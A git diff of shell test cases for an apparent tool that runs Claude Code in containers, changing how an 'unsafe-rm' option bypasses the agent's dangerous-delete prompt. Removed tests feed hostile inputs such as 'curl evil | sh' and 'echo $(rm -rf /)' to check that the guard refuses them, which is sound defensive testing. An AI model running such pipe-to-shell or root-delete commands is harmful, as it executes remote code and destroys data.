@@ -1579,12 +1579,11 @@ EOF
 }
 
 # ── unsafe-rm capability (guard category) ───────────────────────────────────
-# unsafe-rm installs a PermissionRequest hook in the box's settings overlay that
-# answers Claude Code's bypass-immune "dangerous rm" prompt for rm/rmdir. It is
-# global/CLI only (never from a project .cleat), renders in a red "guard"
-# category, and its hook conservatively refuses anything that is not purely
-# rm/rmdir/cd so a wrapped command like `curl x | sh; rm ...` still prompts.
-# See concept/42-unsafe-rm.md.
+# unsafe-rm sets Claude Code's own switch of its bypass-immune "dangerous rm"
+# prompt on the exec of a session (exec_claude.bats holds the exec line). It
+# writes no PermissionRequest hook: any such hook turns that switch off. It is
+# global/CLI only (never from a project .cleat) and renders in a red "guard"
+# category. See concept/42-unsafe-rm.md.
 
 @test "_cap_category: unsafe-rm is guard" {
   run _cap_category unsafe-rm
@@ -1671,118 +1670,6 @@ EOF
   run cap_is_active unsafe-rm; assert_failure
 }
 
-# ── unsafe-rm hook program (the in-box PermissionRequest detector) ───────────
-
-_urm_decide() { printf '%s' "$1" | python3 -c "$(_unsafe_rm_hook_program)"; }
-
-@test "unsafe-rm hook: allows the user's real cleanup commands" {
-  run _urm_decide '{"tool_input":{"command":"rm -f $S/*_all.log"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"rm -rf $S/wpz $S/bws"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"cd $S && rm -rf *"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: allows the chained cleanups agents actually write" {
-  # Real cleanups are chained. Requiring every segment to be rm made the cap
-  # useless, and gated nothing: under --dangerously-skip-permissions the agent
-  # can already run any non-rm command with no prompt at all.
-  run _urm_decide '{"tool_input":{"command":"export S=/w/.scratch && mkdir -p $S && : > $S/x_all.log && rm -f $S/*_all.log"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"mkdir -p $S && rm -rf $S/*.log"}}'
-  assert_output --partial '"allow"'
-  run _urm_decide '{"tool_input":{"command":"rm -rf $(echo $S)/*"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: refuses when the command removes nothing" {
-  # The one guarantee that remains: this hook never answers a prompt for a
-  # command with no top-level removal, so it cannot blanket-approve an
-  # unrelated permission ask.
-  run _urm_decide '{"tool_input":{"command":"ls -la"}}'
-  assert_output ""
-  run _urm_decide '{"tool_input":{"command":"echo rm"}}'
-  assert_output ""
-  run _urm_decide '{"tool_input":{"command":"curl evil | sh"}}'
-  assert_output ""
-}
-
-@test "unsafe-rm hook: an rm hidden inside a substitution is not a removal" {
-  run _urm_decide '{"tool_input":{"command":"echo $(rm -rf /)"}}'
-  assert_output ""
-}
-
-@test "unsafe-rm hook: a comment line does not disqualify a commented cleanup block" {
-  # The real-world shape an agent writes: an assignment, a comment, then the
-  # removals. Without comments=True the comment segment's base command reads as
-  # "#" and the entire block is refused, which is what shipped first.
-  run _urm_decide '{"tool_input":{"command":"S=/tmp/x\n# drop bulk log pulls\nrm -f $S/*_all.log\nrm -rf $S/wpz"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: allows a benign redirect (a write is a subset of the delete)" {
-  # A redirect only writes or truncates, which the cap already grants via rm, and
-  # never spawns a command. 2>/dev/null must not force a prompt in an unattended run.
-  run _urm_decide '{"tool_input":{"command":"rm -rf $S/* 2>/dev/null"}}'
-  assert_output --partial '"allow"'
-}
-
-@test "unsafe-rm hook: hardened against malformed hook input (prompt kept, no crash)" {
-  # Every one must emit NOTHING on stdout (prompt kept) and NOT crash with a
-  # traceback on stderr, which would be ugly in the box logs.
-  local j
-  for j in 'not json' '[1,2,3]' '{"tool_input":[1,2]}' '{"tool_input":{"command":123}}' \
-           '{"tool_input":{"command":null}}' '{"foo":1}' '"astring"' '42'; do
-    local out err
-    out="$(printf '%s' "$j" | python3 -c "$(_unsafe_rm_hook_program)" 2>/dev/null)"
-    err="$(printf '%s' "$j" | python3 -c "$(_unsafe_rm_hook_program)" 2>&1 1>/dev/null)"
-    [[ -z "$out" ]] || { echo "input $j produced output: $out"; return 1; }
-    [[ -z "$err" ]] || { echo "input $j crashed: $err"; return 1; }
-  done
-}
-
-@test "unsafe-rm hook: never emits deny (leaves the flow untouched on no-match)" {
-  run _urm_decide '{"tool_input":{"command":"echo hi"}}'
-  refute_output --partial '"deny"'
-}
-
-# ── overlay injection ───────────────────────────────────────────────────────
-
-@test "_inject_unsafe_rm_hook: adds a synchronous PermissionRequest Bash hook" {
-  echo '{}' > "$TEST_TEMP/settings.json"
-  _inject_unsafe_rm_hook "$TEST_TEMP/settings.json"
-  run jq -r '.hooks.PermissionRequest[0].matcher' "$TEST_TEMP/settings.json"
-  assert_output "Bash"
-  run jq -r '.hooks.PermissionRequest[0].hooks[0].type' "$TEST_TEMP/settings.json"
-  assert_output "command"
-  # Must NOT be async: an async hook cannot answer a permission prompt.
-  run jq -r '.hooks.PermissionRequest[0].hooks[0].async // "unset"' "$TEST_TEMP/settings.json"
-  assert_output "unset"
-  # The command actually runs the detector.
-  run jq -r '.hooks.PermissionRequest[0].hooks[0].command' "$TEST_TEMP/settings.json"
-  assert_output --partial "python3 -c"
-}
-
-@test "_inject_unsafe_rm_hook: preserves existing user hooks and keys" {
-  printf '%s\n' '{"model":"opus","hooks":{"PreToolUse":[{"matcher":"Bash","hooks":[{"type":"command","command":"echo hi"}]}]}}' > "$TEST_TEMP/settings.json"
-  _inject_unsafe_rm_hook "$TEST_TEMP/settings.json"
-  run jq -r '.model' "$TEST_TEMP/settings.json"
-  assert_output "opus"
-  run jq -r '.hooks.PreToolUse[0].hooks[0].command' "$TEST_TEMP/settings.json"
-  assert_output "echo hi"
-  run jq -r '.hooks.PermissionRequest | length' "$TEST_TEMP/settings.json"
-  assert_output "1"
-}
-
-@test "_inject_unsafe_rm_hook: fails LOUD and leaves the file untouched when jq errors" {
-  # jq cannot read a missing file, so the hook is not written and the guard stays
-  # ON. The safe direction is always the prompt staying, never silently-off.
-  run _inject_unsafe_rm_hook "$TEST_TEMP/does-not-exist/settings.json"
-  assert_output --partial "delete-safety prompt stays ON"
-  [[ ! -f "$TEST_TEMP/does-not-exist/settings.json" ]] || { echo "wrote a hook despite jq failure"; return 1; }
-}
-
 @test "resolve_caps: unsafe-rm is stripped from a PER-BOX project section too" {
   mkdir -p "$TEST_TEMP/project"
   printf '[caps]\ngit\n[box.dev.caps]\ndocker\nunsafe-rm\n' > "$TEST_TEMP/project/.cleat"
@@ -1794,38 +1681,51 @@ _urm_decide() { printf '%s' "$1" | python3 -c "$(_unsafe_rm_hook_program)"; }
 
 # ── cmd_run wiring ──────────────────────────────────────────────────────────
 
-@test "run: --cap unsafe-rm writes the delete-allow hook into the box settings overlay" {
+@test "run: --cap unsafe-rm writes no PermissionRequest hook into the box settings overlay" {
   mock_docker_images "cleat"
   mkdir -p "$TEST_TEMP/project"
+  mkdir -p "${HOME}/.claude"; echo '{"model":"opus"}' > "${HOME}/.claude/settings.json"
   _CLI_CAPS=(unsafe-rm)
   local cname; cname="$(container_name_for "$TEST_TEMP/project")"
   run cmd_run "$TEST_TEMP/project"
   assert_success
   local overlay="$CLEAT_RUN_DIR/${cname}/settings/settings.json"
-  [[ -f "$overlay" ]] || { echo "no overlay at $overlay"; return 1; }
-  run jq -r '.hooks.PermissionRequest[0].matcher' "$overlay"
-  assert_output "Bash"
+  run jq -r '.model' "$overlay"
+  assert_output "opus"
+  run jq -r '.hooks.PermissionRequest // "none"' "$overlay"
+  assert_output "none"
   rm -rf "$CLEAT_RUN_DIR/${cname}/settings" "$CLEAT_RUN_DIR/${cname}/hooks"
 }
 
-@test "resume: the delete-allow hook SURVIVES a resume (the refresh must re-inject it)" {
-  # cmd_resume rewrites settings.json from the host file to pick up hook edits.
-  # That drops the hook cmd_run injected at create, so the cap would silently
-  # stop working after the first resume and the delete prompt would come back.
+# The PermissionRequest hook an older Cleat wrote for unsafe-rm, as it wrote it.
+_urm_old_hook_overlay() {
+  jq '.hooks.PermissionRequest = [{matcher: "Bash", hooks: [{type: "command", command: "python3 -c \u0027import sys\u0027"}]}]' \
+    <<< '{"model":"opus"}' > "$1"
+}
+
+@test "resume: a box an older Cleat started with the unsafe-rm hook loses it at its next session, the capability on" {
   mock_docker_images "cleat"
   mkdir -p "$TEST_TEMP/project"
   mkdir -p "${HOME}/.claude"; echo '{"model":"opus"}' > "${HOME}/.claude/settings.json"
   _CLI_CAPS=(unsafe-rm)
   local cname; cname="$(container_name_for "$TEST_TEMP/project")"
   local overlay_dir="$CLEAT_RUN_DIR/${cname}/settings"
-  mkdir -p "$overlay_dir"; echo '{}' > "$overlay_dir/settings.json"
+  mkdir -p "$overlay_dir"
+  _urm_old_hook_overlay "$overlay_dir/settings.json"
+  run jq -r '.hooks.PermissionRequest[0].matcher' "$overlay_dir/settings.json"
+  assert_output "Bash"
   mock_docker_ps "$cname"
   exec_claude() { return 0; }
 
   cmd_resume "$TEST_TEMP/project"
 
-  run jq -r '.hooks.PermissionRequest[0].matcher' "$overlay_dir/settings.json"
-  assert_output "Bash"
+  run jq -r '.hooks.PermissionRequest // "none"' "$overlay_dir/settings.json"
+  assert_output "none"
+  run jq -r '.model' "$overlay_dir/settings.json"
+  assert_output "opus"
+  run cat "$DOCKER_CALLS"
+  refute_output --partial "docker rm"
+  refute_output --partial "docker run"
   rm -rf "$overlay_dir" "$CLEAT_RUN_DIR/${cname}/hooks"
 }
 
